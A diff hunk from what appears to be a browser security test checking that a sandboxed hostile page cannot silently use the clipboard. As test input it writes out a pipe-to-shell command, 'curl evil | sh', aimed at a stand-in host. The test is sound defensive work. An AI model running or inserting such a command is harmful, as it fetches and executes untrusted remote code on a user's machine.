@@ -315,7 +315,8 @@ async function hostile() {
   assert.deepEqual([await did(), await page.call(APP, () => hostile.said ?? null)], [[], null]);
   // Nor does its own page let it, while nobody has pressed anything there. Once somebody has, every engine lets a
   // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
-  assert.deepEqual(await page.call(APP, () => hostile.clipboard), [false, false, "NotAllowedError"]);
+  const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
+  assert.equal(args.body, "clipboard false NotAllowedError");
   await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" }).then((said) => (hostile.copied = said))));
   await until("the bar asking for the copy", async () => (await barred())?.startsWith("Copy"));
   // One thing is asked at a time: the link is let go, unopened.
